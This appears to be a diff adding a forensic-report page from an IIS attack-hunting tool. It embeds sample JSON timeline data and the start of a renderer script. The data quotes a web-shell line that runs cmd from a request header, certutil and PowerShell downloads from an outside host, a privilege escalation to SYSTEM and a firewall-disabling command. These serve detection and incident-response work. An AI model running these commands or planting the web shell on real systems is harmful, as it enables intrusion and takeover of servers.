+<script type="application/json" id="graph-data">{"schema":1,"meta":{"tool":"NemesIIS Hunter","version":"4.1","runUtc":"2026-12-20 09:58:37","cve":"CVE-2026-142748","host":"WEB1","sources":{"iis":true,"httpErr":false,"events":true,"sysmon":true,"hayabusa":true,"mft":false,"amcache":false},"capped":false,"total":22,"shown":22,"warnings":1},"summary":{"firstUtc":"2026-11-20 10:00:00","lastUtc":"2026-11-20 10:50:00","durationText":"50 minute(s)","attackerCount":1,"ranCommandsCount":1,"worstResult":"Commands ran as SYSTEM","worstResultLevel":"critical","commands":8,"filesCreated":0,"filesDeleted":0,"alerts":1,"confirmedTechniques":["T1033","T1059.001","T1059.003","T1105","T1134.001","T1190","T1686.003"],"story":["Step 1, 2026-11-20 10:00:00 UTC: 203.0.113.10 sent a request that ran a command through the injected page. 1 program(s) or command(s) ran on the server, first: cmd /c certutil -urlcache -f ht….","Step 2, 2026-11-20 10:10:00 UTC: 203.0.113.10 sent a request that ran a command through the injected page. 2 program(s) or command(s) ran on the server, first: cmd /c C:\\Windows\\Temp\\SamplePo….","Step 3, 2026-11-20 10:20:00 UTC: 203.0.113.10 sent a request that ran a command through the injected page. 1 program(s) or command(s) ran on the server, first: cmd /c netsh advfirewall set al….","Step 4, 2026-11-20 10:30:00 UTC: 203.0.113.10 sent a request that ran a command through the injected page. 2 program(s) or command(s) ran on the server, first: cmd /c powershell iwr http://19….","Step 5, 2026-11-20 10:40:00 UTC: 203.0.113.10 sent a request that ran a command through the injected page. 1 program(s) or command(s) ran on the server, first: cmd /c powershell iwr http://19….","Step 6, 2026-11-20 10:50:00 UTC: 203.0.113.10 sent a request that ran a command through the injected page. 1 program(s) or command(s) ran on the server, first: cmd /c C:\\odd\\tool.exe 1."],"caveat":"Results can contain false positives. Check every finding against the raw evidence before you report it."},"lanes":[{"key":"ip","label":"Attacker"},{"key":"web","label":"Web request"},{"key":"refused","label":"Refused by HTTP.sys"},{"key":"compiled","label":"Injected page (.compiled)"},{"key":"cmd","label":"Command / program"},{"key":"file","label":"File change"},{"key":"alert","label":"Alert (Sigma / Hayabusa)"}],"tactics":["Initial Access","Execution","Privilege Escalation","Stealth","Defense Impairment","Discovery","Command and Control","Unmapped"],"nodes":[{"id":"N22","order":0,"step":1,"lane":"ip","kind":"ATTACKER","fileOp":null,"utc":"2026-11-20 10:00:00","utcEpochMs":1795168800000,"label":"203.0.113.10","detail":"203.0.113.10: Commands ran as SYSTEM","ips":["203.0.113.10"],"ipBasis":"","match":"","linkedBy":"","strength":3,"why":"","parent":null,"mitre":[],"mitreIds":[],"mitreTactics":[],"user":"","process":"","sha1":"","sha1Source":"","status":"","method":"","uri":"","userAgent":"python","requestId":"","compiledFile":"","compiledUtc":"","evidence":"","raw":"First attack 2026-11-20 10:00:00, last 2026-11-20 10:50:00, 6 attack request(s), 6 command(s), status codes 200 x6","result":"Commands ran as SYSTEM"},{"id":"N1","order":1,"step":1,"lane":"web","kind":"COMMAND","fileOp":null,"utc":"2026-11-20 10:00:00","utcEpochMs":1795168800000,"label":"GET 200 /\u0027cccc0001/.../.../.../.../…","detail":"/\u0027cccc0001/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/default.aspx","ips":["203.0.113.10"],"ipBasis":"Request","match":"Exact","linkedBy":"","strength":3,"why":"IP of the request","parent":"N22","mitre":[{"id":"T1190","name":"Exploit Public-Facing Application","level":"Confirmed","tactics":["Initial Access"]}],"mitreIds":["T1190"],"mitreTactics":["Initial Access"],"user":"","process":"","sha1":"","sha1Source":"","status":"200","method":"GET","uri":"/\u0027cccc0001/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/default.aspx","userAgent":"python","requestId":"cccc0001","compiledFile":"D:\\sample\\c\\default.aspx.1.compiled","compiledUtc":"2026-11-20 10:00:00","evidence":"D:\\sample\\l\\u_ex.log line 2","raw":"Dim r=HttpContext.Current.Response | System.Diagnostics.Process.Start(“cmd”,HttpContext.Current.Request.Headers(“X-C”)) | r.Write(“OK”) | r.End","result":""},{"id":"N2","order":2,"step":1,"lane":"compiled","kind":"COMPILED","fileOp":null,"utc":"2026-11-20 10:00:00","utcEpochMs":1795168800000,"label":"default.aspx.1.compiled","detail":"D:\\sample\\c\\default.aspx.1.compiled","ips":["203.0.113.10"],"ipBasis":"Request","match":"Exact","linkedBy":"","strength":3,"why":"Same record","parent":"N1","mitre":[],"mitreIds":[],"mitreTactics":[],"user":"","process":"","sha1":"","sha1Source":"","status":"200","method":"GET","uri":"/\u0027cccc0001/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/default.aspx","userAgent":"python","requestId":"cccc0001","compiledFile":"D:\\sample\\c\\default.aspx.1.compiled","compiledUtc":"2026-11-20 10:00:00","evidence":"D:\\sample\\l\\u_ex.log line 2","raw":"Dim r=HttpContext.Current.Response | System.Diagnostics.Process.Start(“cmd”,HttpContext.Current.Request.Headers(“X-C”)) | r.Write(“OK”) | r.End","result":""},{"id":"N3","order":3,"step":1,"lane":"cmd","kind":"HOST COMMAND","fileOp":null,"utc":"2026-11-20 10:00:00","utcEpochMs":1795168800100,"label":"cmd /c certutil -urlcache -f ht…","detail":"cmd /c certutil -urlcache -f http://198.51.100.99/a C:\\Windows\\Temp\\SamplePotato.exe","ips":["203.0.113.10"],"ipBasis":"Only this IP fits the time","match":"","linkedBy":"Closest time","strength":2,"why":"Closest time","parent":"N2","mitre":[{"id":"T1059.003","name":"Command and Scripting Interpreter: Windows Command Shell","level":"Confirmed","tactics":["Execution"]},{"id":"T1105","name":"Ingress Tool Transfer","level":"Confirmed","tactics":["Command and Control"]}],"mitreIds":["T1059.003","T1105"],"mitreTactics":["Execution","Command and Control"],"user":"IIS APPPOOL\\DefaultAppPool","process":"C:\\Windows\\System32\\cmd.exe","sha1":"","sha1Source":"cmd.exe: Not recorded","status":"","method":"","uri":"","userAgent":"","requestId":"cccc0001","compiledFile":"","compiledUtc":"","evidence":"D:\\sample\\e\\Sysmon.xml record 9051","raw":"cmd /c certutil -urlcache -f http://198.51.100.99/a C:\\Windows\\Temp\\SamplePotato.exe","result":""},{"id":"N4","order":4,"step":2,"lane":"web","kind":"COMMAND","fileOp":null,"utc":"2026-11-20 10:10:00","utcEpochMs":1795169400000,"label":"GET 200 /\u0027cccc0002/.../.../.../.../…","detail":"/\u0027cccc0002/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/default.aspx","ips":["203.0.113.10"],"ipBasis":"Request","match":"Exact","linkedBy":"","strength":3,"why":"IP of the request","parent":"N22","mitre":[{"id":"T1190","name":"Exploit Public-Facing Application","level":"Confirmed","tactics":["Initial Access"]}],"mitreIds":["T1190"],"mitreTactics":["Initial Access"],"user":"","process":"","sha1":"","sha1Source":"","status":"200","method":"GET","uri":"/\u0027cccc0002/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/default.aspx","userAgent":"python","requestId":"cccc0002","compiledFile":"D:\\sample\\c\\default.aspx.2.compiled","compiledUtc":"2026-11-20 10:10:00","evidence":"D:\\sample\\l\\u_ex.log line 3","raw":"Dim r=HttpContext.Current.Response | System.Diagnostics.Process.Start(“cmd”,HttpContext.Current.Request.Headers(“X-C”)) | r.Write(“OK”) | r.End","result":""},{"id":"N5","order":5,"step":2,"lane":"compiled","kind":"COMPILED","fileOp":null,"utc":"2026-11-20 10:10:00","utcEpochMs":1795169400000,"label":"default.aspx.2.compiled","detail":"D:\\sample\\c\\default.aspx.2.compiled","ips":["203.0.113.10"],"ipBasis":"Request","match":"Exact","linkedBy":"","strength":3,"why":"Same record","parent":"N4","mitre":[],"mitreIds":[],"mitreTactics":[],"user":"","process":"","sha1":"","sha1Source":"","status":"200","method":"GET","uri":"/\u0027cccc0002/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/default.aspx","userAgent":"python","requestId":"cccc0002","compiledFile":"D:\\sample\\c\\default.aspx.2.compiled","compiledUtc":"2026-11-20 10:10:00","evidence":"D:\\sample\\l\\u_ex.log line 3","raw":"Dim r=HttpContext.Current.Response | System.Diagnostics.Process.Start(“cmd”,HttpContext.Current.Request.Headers(“X-C”)) | r.Write(“OK”) | r.End","result":""},{"id":"N6","order":6,"step":2,"lane":"cmd","kind":"HOST COMMAND","fileOp":null,"utc":"2026-11-20 10:10:00","utcEpochMs":1795169400100,"label":"cmd /c C:\\Windows\\Temp\\SamplePo…","detail":"cmd /c C:\\Windows\\Temp\\SamplePotato.exe -cmd \"whoami\"","ips":["203.0.113.10"],"ipBasis":"Only this IP fits the time","match":"","linkedBy":"Closest time","strength":2,"why":"Closest time","parent":"N5","mitre":[{"id":"T1033","name":"System Owner/User Discovery","level":"Confirmed","tactics":["Discovery"]},{"id":"T1059.003","name":"Command and Scripting Interpreter: Windows Command Shell","level":"Confirmed","tactics":["Execution"]}],"mitreIds":["T1033","T1059.003"],"mitreTactics":["Discovery","Execution"],"user":"IIS APPPOOL\\DefaultAppPool","process":"C:\\Windows\\System32\\cmd.exe","sha1":"","sha1Source":"cmd.exe: Not recorded","status":"","method":"","uri":"","userAgent":"","requestId":"cccc0002","compiledFile":"","compiledUtc":"","evidence":"D:\\sample\\e\\Sysmon.xml record 9052","raw":"cmd /c C:\\Windows\\Temp\\SamplePotato.exe -cmd \"whoami\"","result":""},{"id":"N7","order":7,"step":2,"lane":"cmd","kind":"HOST COMMAND, RAISED TO SYSTEM","fileOp":null,"utc":"2026-11-20 10:10:00","utcEpochMs":1795169400200,"label":"whoami","detail":"whoami","ips":["203.0.113.10"],"ipBasis":"Started by a command of this IP","match":"","linkedBy":"Closest time","strength":2,"why":"Closest time","parent":"N5","mitre":[{"id":"T1033","name":"System Owner/User Discovery","level":"Confirmed","tactics":["Discovery"]},{"id":"T1134.001","name":"Access Token Manipulation: Token Impersonation/Theft","level":"Confirmed","tactics":["Stealth","Privilege Escalation"]}],"mitreIds":["T1033","T1134.001"],"mitreTactics":["Discovery","Stealth","Privilege Escalation"],"user":"NT AUTHORITY\\SYSTEM","process":"C:\\Windows\\System32\\whoami.exe","sha1":"","sha1Source":"whoami.exe: Not recorded","status":"","method":"","uri":"","userAgent":"","requestId":"cccc0002","compiledFile":"","compiledUtc":"","evidence":"D:\\sample\\e\\Sysmon.xml record 9057","raw":"whoami","result":""},{"id":"N8","order":8,"step":3,"lane":"web","kind":"COMMAND","fileOp":null,"utc":"2026-11-20 10:20:00","utcEpochMs":1795170000000,"label":"GET 200 /\u0027cccc0003/.../.../.../.../…","detail":"/\u0027cccc0003/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/default.aspx","ips":["203.0.113.10"],"ipBasis":"Request","match":"Exact","linkedBy":"","strength":3,"why":"IP of the request","parent":"N22","mitre":[{"id":"T1190","name":"Exploit Public-Facing Application","level":"Confirmed","tactics":["Initial Access"]}],"mitreIds":["T1190"],"mitreTactics":["Initial Access"],"user":"","process":"","sha1":"","sha1Source":"","status":"200","method":"GET","uri":"/\u0027cccc0003/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/default.aspx","userAgent":"python","requestId":"cccc0003","compiledFile":"D:\\sample\\c\\default.aspx.3.compiled","compiledUtc":"2026-11-20 10:20:00","evidence":"D:\\sample\\l\\u_ex.log line 4","raw":"Dim r=HttpContext.Current.Response | System.Diagnostics.Process.Start(“cmd”,HttpContext.Current.Request.Headers(“X-C”)) | r.Write(“OK”) | r.End","result":""},{"id":"N9","order":9,"step":3,"lane":"compiled","kind":"COMPILED","fileOp":null,"utc":"2026-11-20 10:20:00","utcEpochMs":1795170000000,"label":"default.aspx.3.compiled","detail":"D:\\sample\\c\\default.aspx.3.compiled","ips":["203.0.113.10"],"ipBasis":"Request","match":"Exact","linkedBy":"","strength":3,"why":"Same record","parent":"N8","mitre":[],"mitreIds":[],"mitreTactics":[],"user":"","process":"","sha1":"","sha1Source":"","status":"200","method":"GET","uri":"/\u0027cccc0003/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/default.aspx","userAgent":"python","requestId":"cccc0003","compiledFile":"D:\\sample\\c\\default.aspx.3.compiled","compiledUtc":"2026-11-20 10:20:00","evidence":"D:\\sample\\l\\u_ex.log line 4","raw":"Dim r=HttpContext.Current.Response | System.Diagnostics.Process.Start(“cmd”,HttpContext.Current.Request.Headers(“X-C”)) | r.Write(“OK”) | r.End","result":""},{"id":"N10","order":10,"step":3,"lane":"cmd","kind":"HOST COMMAND","fileOp":null,"utc":"2026-11-20 10:20:00","utcEpochMs":1795170000100,"label":"cmd /c netsh advfirewall set al…","detail":"cmd /c netsh advfirewall set allprofiles state off","ips":["203.0.113.10"],"ipBasis":"Only this IP fits the time","match":"","linkedBy":"Closest time","strength":2,"why":"Closest time","parent":"N9","mitre":[{"id":"T1059.003","name":"Command and Scripting Interpreter: Windows Command Shell","level":"Confirmed","tactics":["Execution"]},{"id":"T1686.003","name":"Disable or Modify System Firewall: Windows Host Firewall","level":"Confirmed","tactics":["Defense Impairment"]},{"id":"T1574.001","name":"","level":"Hayabusa hint","tactics":["Unmapped"]}],"mitreIds":["T1059.003","T1686.003","T1574.001"],"mitreTactics":["Execution","Defense Impairment","Unmapped"],"user":"IIS APPPOOL\\DefaultAppPool","process":"C:\\Windows\\System32\\cmd.exe","sha1":"","sha1Source":"cmd.exe: Not recorded","status":"","method":"","uri":"","userAgent":"","requestId":"cccc0003","compiledFile":"","compiledUtc":"","evidence":"D:\\sample\\e\\Sysmon.xml record 9053","raw":"cmd /c netsh advfirewall set allprofiles state off","result":""},{"id":"N11","order":11,"step":3,"lane":"alert","kind":"ALERT","fileOp":null,"utc":"2026-11-20 10:20:00","utcEpochMs":1795170000100,"label":"[high] Rule A","detail":"[high] Rule A","ips":["203.0.113.10"],"ipBasis":"Only this IP fits the time","match":"","linkedBy":"","strength":3,"why":"Same record","parent":"N10","mitre":[],"mitreIds":[],"mitreTactics":[],"user":"","process":"","sha1":"","sha1Source":"","status":"","method":"","uri":"","userAgent":"","requestId":"","compiledFile":"","compiledUtc":"","evidence":"","raw":"","result":""},{"id":"N12","order":12,"step":4,"lane":"web","kind":"COMMAND","fileOp":null,"utc":"2026-11-20 10:30:00","utcEpochMs":1795170600000,"label":"GET 200 /\u0027cccc0004/.../.../.../.../…","detail":"/\u0027cccc0004/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/default.aspx","ips":["203.0.113.10"],"ipBasis":"Request","match":"Exact","linkedBy":"","strength":3,"why":"IP of the request","parent":"N22","mitre":[{"id":"T1190","name":"Exploit Public-Facing Application","level":"Confirmed","tactics":["Initial Access"]}],"mitreIds":["T1190"],"mitreTactics":["Initial Access"],"user":"","process":"","sha1":"","sha1Source":"","status":"200","method":"GET","uri":"/\u0027cccc0004/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/default.aspx","userAgent":"python","requestId":"cccc0004","compiledFile":"D:\\sample\\c\\default.aspx.4.compiled","compiledUtc":"2026-11-20 10:30:00","evidence":"D:\\sample\\l\\u_ex.log line 5","raw":"Dim r=HttpContext.Current.Response | System.Diagnostics.Process.Start(“cmd”,HttpContext.Current.Request.Headers(“X-C”)) | r.Write(“OK”) | r.End","result":""},{"id":"N13","order":13,"step":4,"lane":"compiled","kind":"COMPILED","fileOp":null,"utc":"2026-11-20 10:30:00","utcEpochMs":1795170600000,"label":"default.aspx.4.compiled","detail":"D:\\sample\\c\\default.aspx.4.compiled","ips":["203.0.113.10"],"ipBasis":"Request","match":"Exact","linkedBy":"","strength":3,"why":"Same record","parent":"N12","mitre":[],"mitreIds":[],"mitreTactics":[],"user":"","process":"","sha1":"","sha1Source":"","status":"200","method":"GET","uri":"/\u0027cccc0004/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/default.aspx","userAgent":"python","requestId":"cccc0004","compiledFile":"D:\\sample\\c\\default.aspx.4.compiled","compiledUtc":"2026-11-20 10:30:00","evidence":"D:\\sample\\l\\u_ex.log line 5","raw":"Dim r=HttpContext.Current.Response | System.Diagnostics.Process.Start(“cmd”,HttpContext.Current.Request.Headers(“X-C”)) | r.Write(“OK”) | r.End","result":""},{"id":"N14","order":14,"step":4,"lane":"cmd","kind":"HOST COMMAND","fileOp":null,"utc":"2026-11-20 10:30:00","utcEpochMs":1795170600100,"label":"cmd /c powershell iwr http://19…","detail":"cmd /c powershell iwr http://198.51.100.99/b -OutFile C:\\denied.exe","ips":["203.0.113.10"],"ipBasis":"Only this IP fits the time","match":"","linkedBy":"Closest time","strength":2,"why":"Closest time","parent":"N13","mitre":[{"id":"T1059.001","name":"Command and Scripting Interpreter: PowerShell","level":"Confirmed","tactics":["Execution"]},{"id":"T1059.003","name":"Command and Scripting Interpreter: Windows Command Shell","level":"Confirmed","tactics":["Execution"]},{"id":"T1105","name":"Ingress Tool Transfer","level":"Confirmed","tactics":["Command and Control"]}],"mitreIds":["T1059.001","T1059.003","T1105"],"mitreTactics":["Execution","Command and Control"],"user":"IIS APPPOOL\\DefaultAppPool","process":"C:\\Windows\\System32\\cmd.exe","sha1":"","sha1Source":"cmd.exe: Not recorded","status":"","method":"","uri":"","userAgent":"","requestId":"cccc0004","compiledFile":"","compiledUtc":"","evidence":"D:\\sample\\e\\Sysmon.xml record 9054","raw":"cmd /c powershell iwr http://198.51.100.99/b -OutFile C:\\denied.exe","result":""},{"id":"N15","order":15,"step":4,"lane":"cmd","kind":"HOST COMMAND","fileOp":null,"utc":"2026-11-20 10:30:00","utcEpochMs":1795170600200,"label":"powershell iwr http://198.51.10…","detail":"powershell iwr http://198.51.100.99/b -OutFile C:\\denied.exe","ips":["203.0.113.10"],"ipBasis":"Started by a command of this IP","match":"","linkedBy":"Closest time","strength":2,"why":"Closest time","parent":"N13","mitre":[{"id":"T1059.001","name":"Command and Scripting Interpreter: PowerShell","level":"Confirmed","tactics":["Execution"]},{"id":"T1105","name":"Ingress Tool Transfer","level":"Confirmed","tactics":["Command and Control"]}],"mitreIds":["T1059.001","T1105"],"mitreTactics":["Execution","Command and Control"],"user":"IIS APPPOOL\\DefaultAppPool","process":"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe","sha1":"","sha1Source":"powershell.exe: Not recorded","status":"","method":"","uri":"","userAgent":"","requestId":"cccc0004","compiledFile":"","compiledUtc":"","evidence":"D:\\sample\\e\\Sysmon.xml record 9058","raw":"powershell iwr http://198.51.100.99/b -OutFile C:\\denied.exe","result":""},{"id":"N16","order":16,"step":5,"lane":"web","kind":"COMMAND","fileOp":null,"utc":"2026-11-20 10:40:00","utcEpochMs":1795171200000,"label":"GET 200 /\u0027cccc0005/.../.../.../.../…","detail":"/\u0027cccc0005/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/default.aspx","ips":["203.0.113.10"],"ipBasis":"Request","match":"Exact","linkedBy":"","strength":3,"why":"IP of the request","parent":"N22","mitre":[{"id":"T1190","name":"Exploit Public-Facing Application","level":"Confirmed","tactics":["Initial Access"]}],"mitreIds":["T1190"],"mitreTactics":["Initial Access"],"user":"","process":"","sha1":"","sha1Source":"","status":"200","method":"GET","uri":"/\u0027cccc0005/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/default.aspx","userAgent":"python","requestId":"cccc0005","compiledFile":"D:\\sample\\c\\default.aspx.5.compiled","compiledUtc":"2026-11-20 10:40:00","evidence":"D:\\sample\\l\\u_ex.log line 6","raw":"Dim r=HttpContext.Current.Response | System.Diagnostics.Process.Start(“cmd”,HttpContext.Current.Request.Headers(“X-C”)) | r.Write(“OK”) | r.End","result":""},{"id":"N17","order":17,"step":5,"lane":"compiled","kind":"COMPILED","fileOp":null,"utc":"2026-11-20 10:40:00","utcEpochMs":1795171200000,"label":"default.aspx.5.compiled","detail":"D:\\sample\\c\\default.aspx.5.compiled","ips":["203.0.113.10"],"ipBasis":"Request","match":"Exact","linkedBy":"","strength":3,"why":"Same record","parent":"N16","mitre":[],"mitreIds":[],"mitreTactics":[],"user":"","process":"","sha1":"","sha1Source":"","status":"200","method":"GET","uri":"/\u0027cccc0005/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/default.aspx","userAgent":"python","requestId":"cccc0005","compiledFile":"D:\\sample\\c\\default.aspx.5.compiled","compiledUtc":"2026-11-20 10:40:00","evidence":"D:\\sample\\l\\u_ex.log line 6","raw":"Dim r=HttpContext.Current.Response | System.Diagnostics.Process.Start(“cmd”,HttpContext.Current.Request.Headers(“X-C”)) | r.Write(“OK”) | r.End","result":""},{"id":"N18","order":18,"step":5,"lane":"cmd","kind":"HOST COMMAND","fileOp":null,"utc":"2026-11-20 10:40:00","utcEpochMs":1795171200100,"label":"cmd /c powershell iwr http://19…","detail":"cmd /c powershell iwr http://198.51.100.99/c -OutFile $out","ips":["203.0.113.10"],"ipBasis":"Only this IP fits the time","match":"","linkedBy":"Closest time","strength":2,"why":"Closest time","parent":"N17","mitre":[{"id":"T1059.001","name":"Command and Scripting Interpreter: PowerShell","level":"Confirmed","tactics":["Execution"]},{"id":"T1059.003","name":"Command and Scripting Interpreter: Windows Command Shell","level":"Confirmed","tactics":["Execution"]},{"id":"T1105","name":"Ingress Tool Transfer","level":"Confirmed","tactics":["Command and Control"]}],"mitreIds":["T1059.001","T1059.003","T1105"],"mitreTactics":["Execution","Command and Control"],"user":"IIS APPPOOL\\DefaultAppPool","process":"C:\\Windows\\System32\\cmd.exe","sha1":"","sha1Source":"cmd.exe: Not recorded","status":"","method":"","uri":"","userAgent":"","requestId":"cccc0005","compiledFile":"","compiledUtc":"","evidence":"D:\\sample\\e\\Sysmon.xml record 9055","raw":"cmd /c powershell iwr http://198.51.100.99/c -OutFile $out","result":""},{"id":"N19","order":19,"step":6,"lane":"web","kind":"COMMAND","fileOp":null,"utc":"2026-11-20 10:50:00","utcEpochMs":1795171800000,"label":"GET 200 /\u0027cccc0006/.../.../.../.../…","detail":"/\u0027cccc0006/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/default.aspx","ips":["203.0.113.10"],"ipBasis":"Request","match":"Exact","linkedBy":"","strength":3,"why":"IP of the request","parent":"N22","mitre":[{"id":"T1190","name":"Exploit Public-Facing Application","level":"Confirmed","tactics":["Initial Access"]}],"mitreIds":["T1190"],"mitreTactics":["Initial Access"],"user":"","process":"","sha1":"","sha1Source":"","status":"200","method":"GET","uri":"/\u0027cccc0006/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/default.aspx","userAgent":"python","requestId":"cccc0006","compiledFile":"D:\\sample\\c\\default.aspx.6.compiled","compiledUtc":"2026-11-20 10:50:00","evidence":"D:\\sample\\l\\u_ex.log line 7","raw":"Dim r=HttpContext.Current.Response | System.Diagnostics.Process.Start(“cmd”,HttpContext.Current.Request.Headers(“X-C”)) | r.Write(“OK”) | r.End","result":""},{"id":"N20","order":20,"step":6,"lane":"compiled","kind":"COMPILED","fileOp":null,"utc":"2026-11-20 10:50:00","utcEpochMs":1795171800000,"label":"default.aspx.6.compiled","detail":"D:\\sample\\c\\default.aspx.6.compiled","ips":["203.0.113.10"],"ipBasis":"Request","match":"Exact","linkedBy":"","strength":3,"why":"Same record","parent":"N19","mitre":[],"mitreIds":[],"mitreTactics":[],"user":"","process":"","sha1":"","sha1Source":"","status":"200","method":"GET","uri":"/\u0027cccc0006/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/default.aspx","userAgent":"python","requestId":"cccc0006","compiledFile":"D:\\sample\\c\\default.aspx.6.compiled","compiledUtc":"2026-11-20 10:50:00","evidence":"D:\\sample\\l\\u_ex.log line 7","raw":"Dim r=HttpContext.Current.Response | System.Diagnostics.Process.Start(“cmd”,HttpContext.Current.Request.Headers(“X-C”)) | r.Write(“OK”) | r.End","result":""},{"id":"N21","order":21,"step":6,"lane":"cmd","kind":"HOST COMMAND","fileOp":null,"utc":"2026-11-20 10:50:00","utcEpochMs":1795171800100,"label":"cmd /c C:\\odd\\tool.exe 1","detail":"cmd /c C:\\odd\\tool.exe 1","ips":["203.0.113.10"],"ipBasis":"Only this IP fits the time","match":"","linkedBy":"Closest time","strength":2,"why":"Closest time","parent":"N20","mitre":[{"id":"T1059.003","name":"Command and Scripting Interpreter: Windows Command Shell","level":"Confirmed","tactics":["Execution"]}],"mitreIds":["T1059.003"],"mitreTactics":["Execution"],"user":"IIS APPPOOL\\DefaultAppPool","process":"C:\\Windows\\System32\\cmd.exe","sha1":"","sha1Source":"cmd.exe: Not recorded","status":"","method":"","uri":"","userAgent":"","requestId":"cccc0006","compiledFile":"","compiledUtc":"","evidence":"D:\\sample\\e\\Sysmon.xml record 9056","raw":"cmd /c C:\\odd\\tool.exe 1","result":""}],"edges":[{"from":"N1","to":"N2","strength":3,"why":"Same record"},{"from":"N4","to":"N5","strength":3,"why":"Same record"},{"from":"N8","to":"N9","strength":3,"why":"Same record"},{"from":"N10","to":"N11","strength":3,"why":"Same record"},{"from":"N12","to":"N13","strength":3,"why":"Same record"},{"from":"N16","to":"N17","strength":3,"why":"Same record"},{"from":"N19","to":"N20","strength":3,"why":"Same record"},{"from":"N22","to":"N1","strength":3,"why":"IP of the request"},{"from":"N2","to":"N3","strength":2,"why":"Closest time"},{"from":"N22","to":"N4","strength":3,"why":"IP of the request"},{"from":"N5","to":"N6","strength":2,"why":"Closest time"},{"from":"N5","to":"N7","strength":2,"why":"Closest time"},{"from":"N22","to":"N8","strength":3,"why":"IP of the request"},{"from":"N9","to":"N10","strength":2,"why":"Closest time"},{"from":"N22","to":"N12","strength":3,"why":"IP of the request"},{"from":"N13","to":"N14","strength":2,"why":"Closest time"},{"from":"N13","to":"N15","strength":2,"why":"Closest time"},{"from":"N22","to":"N16","strength":3,"why":"IP of the request"},{"from":"N17","to":"N18","strength":2,"why":"Closest time"},{"from":"N22","to":"N19","strength":3,"why":"IP of the request"},{"from":"N20","to":"N21","strength":2,"why":"Closest time"}]}</script>
+<script>
+(function () {
+'use strict';
+var D = JSON.parse(document.getElementById('graph-data').textContent);
+var SVG = 'http://www.w3.org/2000/svg';
+var LANES = [
+  { key: 'ip', label: 'Attacker' }, { key: 'web', label: 'Web request' }, { key: 'refused', label: 'Refused by HTTP.sys' },
+  { key: 'compiled', label: 'Injected page (.compiled)' }, { key: 'cmd', label: 'Command / program' }, { key: 'file', label: 'File change' },
+  { key: 'alert', label: 'Alert (Sigma / Hayabusa)' }
+];
+var LANE_NAME = {}; LANES.forEach(function (l) { LANE_NAME[l.key] = l.label; });
+var FILE_OPS = [['created', 'Created', '+'], ['changed', 'Changed', '\u270E'], ['renamed', 'Renamed', '\u21BB'], ['deleted', 'Deleted', '\u2715']];
+var TACTIC_ORDER = ['Reconnaissance', 'Resource Development', 'Initial Access', 'Execution', 'Persistence', 'Privilege Escalation', 'Stealth', 'Defense Impairment',
+  'Defense Evasion', 'Credential Access', 'Discovery', 'Lateral Movement', 'Collection', 'Command and Control', 'Exfiltration', 'Impact', 'Unmapped'];
+var STRENGTH = { 3: 'Strong', 2: 'Medium', 1: 'Weak' };
+var STRENGTH_LONG = { 3: 'Strong (exact)', 2: 'Medium (probable)', 1: 'Weak (time window or several IPs)' };
+var WHY = { 'Same record': 'the same log record', 'IP of the request': 'the IP in the web request', 'Closest time': 'closest time to the request',
+  'File name': 'the file name in the logs', 'Process tree': 'the process tree (parent program)', 'Same step only': 'only the same attack step', 'Not linked': 'not linked to anything' };
+var LEVEL_ICON = { good: '\u2713', warning: '!', serious: '\u25B2', critical: '\u2B23' };
+var LABEL_W = 200, SLOT = 64, GAP = 30, LANE_H = 78, LANE_MIN = 26, TOP = 24, AXIS_H = 40;
+
+var nodes = D.nodes || [], edges = D.edges || [], meta = D.meta || {}, sum = D.summary || {};
+var byId = {}, children = {};
+nodes.forEach(function (n) { byId[n.id] = n; n.ips = n.ips || []; n.mitre = n.mitre || []; n.mitreIds = n.mitreIds || []; n.mitreTactics = n.mitreTactics || []; n.strength = n.strength || 3; });
